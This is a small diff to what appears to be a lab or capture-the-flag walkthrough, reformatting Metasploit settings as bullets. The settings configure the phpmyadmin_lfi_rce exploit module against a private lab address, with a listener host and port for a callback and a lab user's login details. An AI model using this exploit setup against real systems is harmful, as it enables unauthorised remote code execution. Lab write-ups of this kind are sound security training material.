@@ -23,10 +23,10 @@
 * Use the exploit: `exploit/multi/http/phpmyadmin_lfi_rce`
 
 #### Options:
-RHOST: `set RHOST 10.0.5.32`
-LHOST: `set LHOST wg0`
-LPORT: `set LPORT 80`
-RPORT: `set RPORT 80`
-USERNAME: `set USERNAME gandalf`
-PASSWORD: `set PASSWORD PASSWORD_FOR_GANDALF`
+* RHOST: `set RHOST 10.0.5.32`
+* LHOST: `set LHOST wg0`
+* LPORT: `set LPORT 80`
+* RPORT: `set RPORT 80`
+* USERNAME: `set USERNAME gandalf`
+* PASSWORD: `set PASSWORD PASSWORD_FOR_GANDALF`
 
